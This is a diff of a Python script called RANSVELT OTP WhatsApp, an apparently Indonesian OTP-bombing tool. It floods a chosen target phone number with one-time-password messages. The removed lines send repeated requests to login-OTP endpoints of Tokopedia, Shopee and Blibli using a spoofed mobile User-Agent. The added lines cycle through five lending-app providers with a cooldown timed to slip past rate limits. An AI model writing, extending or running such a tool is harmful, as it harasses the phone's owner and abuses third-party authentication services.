@@ -1,141 +1,183 @@
-#!/usr/bin/env python3
-# ╔══════════════════════════════════════╗
-# ║      RANSVELT OTP WHATSAPP v1.1      ║
-# ║       Powered by Nethraven AI        ║
-# ╚══════════════════════════════════════╝
+from __future__ import annotations
 
-import requests
-import json
-import os
+import math
+import re
+import shutil
 import time
-import random
-import sys
-from colorama import Fore, Style, init
 
-init(autoreset=True)
+from rich.console import Console
+from rich.text import Text
+from rich.theme import Theme
 
-# ================== LOAD CONFIG (opsional) ==================
-DEFAULT_JUMLAH = 10
-DEFAULT_DELAY  = 3
+from provider.adakami_provider import send_otp as adakami_send_otp
+from provider.indosaku_provider import send_otp as indosaku_send_otp
+from provider.kredione_provider import send_otp as kredione_send_otp
+from provider.rc_provider import send_otp as rc_send_otp
+from provider.kreditnavigator_provider import send_otp as kreditnavigator_send_otp
 
-if os.path.exists("config.json"):
-    with open("config.json") as f:
-        config = json.load(f)
-    DEFAULT_JUMLAH = int(config.get("jumlah_spam", 10))
-    DEFAULT_DELAY  = int(config.get("delay", 3))
+COOLDOWN_SECONDS = 62
 
-HEADERS = {
-    "User-Agent": "Mozilla/5.0 (Linux; Android 13) AppleWebKit/537.36 "
-                  "(KHTML, like Gecko) Chrome/120.0 Mobile Safari/537.36",
-    "Content-Type": "application/json"
+PROVIDERS: list[tuple[str, object]] = [
+    ("AdaKami",          adakami_send_otp),
+    ("Indosaku",         indosaku_send_otp),
+    ("KrediOne",         kredione_send_otp),
+    ("RupiahCepat",      rc_send_otp),
+    ("KreditNavigator",  kreditnavigator_send_otp),
+]
+
+# ===== Gliph huruf untuk banner "RANSVELT" =====
+_BLOCK_GLYPHS: dict[str, tuple[str, ...]] = {
+    "R": ("██████╗ ", "██╔══██╗", "██████╔╝", "██╔══██╗", "██║  ██║", "╚═╝  ╚═╝"),
+    "A": (" █████╗ ", "██╔══██╗", "███████║", "██╔══██║", "██║  ██║", "╚═╝  ╚═╝"),
+    "N": ("███╗   ██╗", "████╗  ██║", "██╔██╗ ██║", "██║╚██╗██║", "██║ ╚████║", "╚═╝  ╚═══╝"),
+    "S": ("███████╗", "██╔════╝", "███████╗", "╚════██║", "███████║", "╚══════╝"),
+    "V": ("██╗   ██╗", "██║   ██║", "██║   ██║", "╚██╗ ██╔╝", " ╚████╔╝ ", "  ╚═══╝  "),
+    "E": ("███████╗", "██╔════╝", "█████╗  ", "██╔══╝  ", "███████╗", "╚══════╝"),
+    "L": ("██╗     ", "██║     ", "██║     ", "██║     ", "███████╗", "╚══════╝"),
+    "T": ("████████╗", "╚══██╔══╝", "   ██║   ", "   ██║   ", "   ██║   ", "   ╚═╝   "),
 }
+_WORD = "RANSVELT"
 
-# ================== DAFTAR API OTP ==================
-def api_tokopedia(no):
-    url = "https://www.tokopedia.com/handset/api/v2/otp/request"
-    payload = {"phone": no, "channel": "sms"}
-    return requests.post(url, json=payload, headers=HEADERS, timeout=10).status_code == 200
+THEME = Theme(
+    {
+        "accent": "cyan",
+        "muted": "dim",
+        "success": "green",
+        "warning": "yellow",
+        "error": "red bold",
+    }
+)
 
-def api_shopee(no):
-    url = "https://shopee.co.id/api/v4/account/login_by_phone_or_email/send_otp"
-    payload = {"phone": no, "type": "whatsapp", "scenario": "login_by_whatsapp"}
-    return requests.post(url, json=payload, headers=HEADERS, timeout=10).status_code == 200
+console = Console(theme=THEME, highlight=False, color_system="standard")
 
-def api_blibli(no):
-    url = "https://www.blibli.com/backend/_generate-login-otp"
-    payload = {"msisdn": no, "reqType": "REGISTRATION"}
-    return requests.post(url, data=payload, headers=HEADERS, timeout=10).status_code == 200
 
-API_LIST = {
-    "tokopedia": api_tokopedia,
-    "shopee":    api_shopee,
-    "blibli":    api_blibli
-}
+def _term_width() -> int:
+    return min(96, shutil.get_terminal_size((96, 24)).columns)
 
-# ================== BANNER ==================
-def banner():
-    print(Fore.CYAN + Style.BRIGHT + """
-╔═══════════════════════════════════════╗
-║   ⚡ RANSVELT OTP WHATSAPP ⚡ v1.1     ║
-║        Powered by Nethraven AI        ║
-╚═══════════════════════════════════════╝
-""")
 
-# ================== INPUT TARGET ==================
-def input_target():
+def _build_block_rows(word: str) -> list[Text]:
+    rows: list[Text] = []
+    for row in range(6):
+        line = Text()
+        for letter in word:
+            for ch in _BLOCK_GLYPHS[letter][row]:
+                line.append(ch, "bold cyan" if ch == "█" else "dim")
+        rows.append(line)
+    return rows
+
+
+def print_banner() -> None:
+    width = _term_width()
+    console.print()
+    sample = sum(len(_BLOCK_GLYPHS[c][0]) for c in _WORD)
+    if sample <= width:
+        for row in _build_block_rows(_WORD):
+            console.print(row, width=width)
+    else:
+        console.print("RANSVELT", style="bold cyan")
+    console.print()
+    console.print("RANSVELT OTP WHATSAPP", style="bold")
+    console.print("Multi-provider · Rotating cycle · Auto cooldown", style="muted")
+    console.print()
+
+
+def normalize_phone(value: str) -> str:
+    value = re.sub(r"\D", "", value)
+    if value.startswith("62"):
+        value = "0" + value[2:]
+    return value
+
+
+def countdown(seconds: float) -> None:
+    end = time.monotonic() + seconds
     while True:
-        no = input(Fore.YELLOW + "[?] Masukkan nomor target (62xxx): ").strip()
-
-        if not no.isdigit():
-            print(Fore.RED + "[!] Nomor harus angka semua!\n")
-            continue
-        if not no.startswith("62"):
-            print(Fore.RED + "[!] Awali dengan 62 (contoh: 628123456789)\n")
-            continue
-        return no
-
-def input_jumlah():
-    try:
-        val = input(Fore.YELLOW + f"[?] Jumlah kirim (default {DEFAULT_JUMLAH}): ").strip()
-        return int(val) if val else DEFAULT_JUMLAH
-    except ValueError:
-        return DEFAULT_JUMLAH
-
-def input_delay():
-    try:
-        val = input(Fore.YELLOW + f"[?] Delay/detik (default {DEFAULT_DELAY}): ").strip()
-        return int(val) if val else DEFAULT_DELAY
-    except ValueError:
-        return DEFAULT_DELAY
-
-# ================== PROSES ==================
-def kirim_otp(target, jumlah, delay):
-    mode = input(Fore.YELLOW + "[?] Mode [1=random / 2=all]: ").strip()
-    mode = "all" if mode == "2" else "random"
-
-    print(Fore.CYAN + "\n[*] Target : " + target)
-    print("[*] Mode   : " + mode.upper())
-    print(f"[*] Jumlah : {jumlah}x")
-    print(f"[*] Delay  : {delay}s")
-    print("-" * 45 + "\n")
-
-    sukses, gagal = 0, 0
-    for i in range(1, jumlah + 1):
-        apis = list(API_LIST.values()) if mode == "all" else [random.choice(list(API_LIST.values()))]
-
-        for api in apis:
-            try:
-                if api(target):
-                    sukses += 1
-                    print(Fore.GREEN + f"[{i}/{jumlah}] ✅ Terkirim via {api.__name__}")
-                else:
-                    gagal += 1
-                    print(Fore.RED + f"[{i}/{jumlah}] ❌ Gagal ({api.__name__})")
-            except Exception as e:
-                gagal += 1
-                print(Fore.RED + f"[{i}/{jumlah}] ❌ Error ({api.__name__})")
-
-        time.sleep(delay)
-
-    print("\n" + "-" * 45)
-    print(Fore.GREEN + Style.BRIGHT + f"[✓] SELESAI → Sukses: {sukses} | Gagal: {gagal}\n")
-
-# ================== MAIN ==================
-def main():
-    banner()
-
-    # Loop utama biar bisa ganti target tanpa restart
-    while True:
-        target = input_target()
-        jumlah = input_jumlah()
-        delay  = input_delay()
-        kirim_otp(target, jumlah, delay)
-
-        ulang = input(Fore.CYAN + "[?] Ulangi dengan target lain? [y/n]: ").strip().lower()
-        if ulang != "y":
-            print(Fore.CYAN + "\n[•] Makasih udah pakai RansVelt OTP WhatsApp! 👋\n")
+        remaining = end - time.monotonic()
+        if remaining <= 0:
             break
-        print("\n")
+        mins, secs = divmod(math.ceil(remaining), 60)
+        print(f"\r  Cooldown: {mins:02d}:{secs:02d} ...", end="", flush=True)
+        time.sleep(min(0.5, remaining))
+    print("\r" + " " * 30 + "\r", end="", flush=True)
+
+
+def read_input() -> tuple[str, int] | None:
+    no_hp = normalize_phone(input("  Nomor HP     : ").strip())
+
+    if not re.fullmatch(r"08\d{8,14}", no_hp):
+        console.print("\n  [!] Nomor HP tidak valid. Contoh: 08978397772\n", style="error")
+        return None
+
+    raw = input("  Jumlah resend : ").strip()
+    try:
+        jml_resend = int(raw) if raw else 0
+    except ValueError:
+        console.print("\n  [!] Jumlah resend harus berupa angka.\n", style="error")
+        return None
+
+    if jml_resend < 1:
+        console.print("\n  [!] Jumlah resend minimal 1.\n", style="error")
+        return None
+
+    return no_hp, jml_resend
+
+
+def run_cycle(no_hp: str, cycle: int, total: int) -> None:
+    width = _term_width()
+    divider = "─" * min(50, width - 2)
+
+    console.print()
+    console.print(f"  {divider}", style="muted")
+    header = Text()
+    header.append(f"  Siklus {cycle}/{total}", style="bold accent")
+    header.append(f"  ·  Target: {no_hp}", style="muted")
+    console.print(header)
+    console.print(f"  {divider}", style="muted")
+
+    col_w = 40
+    for name, send_fn in PROVIDERS:
+        label = f"  [RANSVELT] Request OTP → {name}"
+        print(f"{label:<{col_w}}", end="", flush=True)
+
+        ok = False
+        try:
+            ok = send_fn(no_hp)  # type: ignore[call-arg]
+        except Exception:  # pylint: disable=broad-except
+            ok = False
+
+        if ok:
+            console.print("[ [success]OK[/success] ]")
+        else:
+            console.print("[ [error]Gagal[/error] ]")
+
+    console.print(f"  {divider}", style="muted")
+
+
+def main() -> None:
+    print_banner()
+
+    data = read_input()
+    if data is None:
+        return
+
+    no_hp, jml_resend = data
+
+    try:
+        for i in range(1, jml_resend + 1):
+            run_cycle(no_hp, i, jml_resend)
+
+            if i < jml_resend:
+                console.print(
+                    f"\n  Cooldown {COOLDOWN_SECONDS} detik sebelum siklus berikutnya...",
+                    style="muted",
+                )
+                countdown(COOLDOWN_SECONDS)
+
+    except KeyboardInterrupt:
+        console.print("\n\n  [!] Dibatalkan oleh pengguna.\n", style="warning")
+        return
+
+    console.print("\n  RansVelt OTP — Selesai. Semua siklus telah dijalankan.\n", style="success")
+
 
 if __name__ == "__main__":
     main()
